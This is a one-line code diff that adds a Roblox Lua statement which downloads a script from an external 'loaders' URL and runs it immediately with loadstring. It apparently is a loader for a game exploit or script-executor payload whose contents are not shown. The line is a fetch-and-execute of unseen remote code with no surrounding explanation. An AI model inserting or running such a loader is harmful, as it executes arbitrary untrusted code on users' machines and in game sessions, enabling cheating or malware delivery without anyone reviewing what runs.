@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.jnkie.com/api/v1/loaders/public/4b9f7ecd68efe26785fa71cfd8e7d2b37dc92640b98d5e52ba2abe37c16effcd/download"))()
